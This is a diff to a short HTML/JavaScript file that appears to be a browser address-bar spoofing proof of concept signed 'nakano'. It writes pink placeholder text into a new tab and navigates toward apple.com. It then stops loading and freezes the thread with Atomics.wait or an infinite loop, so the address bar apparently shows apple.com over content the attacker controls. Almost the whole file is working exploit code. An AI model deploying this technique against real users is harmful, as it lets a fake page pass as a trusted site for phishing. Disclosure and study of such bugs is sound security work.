@@ -12,34 +12,26 @@
         tab.document.write(`
 
         // Fake content
-
-            <h1 id="content1" style="display: block; font-size: 50px; color: pink; text-align: center; position: fixed; inset: 0; height: fit-content; margin: auto;">
-            Pls visit Google.com
-            </h1>
-
-            <h1 id="content2" style="display: none; font-size: 50px; color: pink; text-align: center; position: fixed; inset: 0; height: fit-content; margin: auto;">
-            Address spoofed by nakano
-            </h1>
-
-            <script>
-                setTimeout(() => {
-                    document.getElementById("content1").style.display = "none";
-                    document.getElementById("content2").style.display = "block";
-                }, 5000);
-
-                setTimeout(() => {
-                    window.stop();
-
-                    try {
-                        const sab = new SharedArrayBuffer(4);
-                        const view = new Int32Array(sab);
-
-                        Atomics.wait(view, 0, 0, 9999999);
-                    } catch (e) {
-                        while (true) {}
-                    }
-                }, 5000);
-            <\/script>
+        <h1 style="font-size: 50px; color: pink; text-align: center ; position: fixed; margin: auto; inset: 0; height: fit-content;">Address spoofing by nakano</h1>
         `);
+        tab.document.close
+
+        // Trigger Attack
+        setTimeout(() => {
+            location.href = 'https://apple.com'
+        }, 1);
+
+        setTimeout(() => {
+            window.stop()
+
+            try {
+            const sab = new SharedArrayBuffer(4);
+            const view = new Int32Array(sab);
+
+            Atomics.wait(view, 0, 0, 9999999)
+            } catch (e) {
+                while(true) {}
+            }
+        }, 490);
     }
 </script>
